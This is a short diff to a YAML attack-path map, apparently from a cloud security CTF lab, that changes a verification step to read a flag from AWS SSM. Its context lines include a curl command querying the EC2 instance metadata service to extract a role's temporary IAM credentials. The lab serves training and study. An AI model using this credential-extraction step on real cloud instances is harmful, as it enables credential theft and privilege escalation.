@@ -90,7 +90,7 @@ attackMap:
         - description: "Extract the temporary credentials for the attached role"
           command: "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE_NAME"
         - description: "Verify administrator access with the extracted credentials"
-          command: "aws iam list-users --max-items 1"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/ec2instanceconnect-003-to-admin --query 'Parameter.Value' --output text"
 
     - from: target-role
       to: ctf-flag
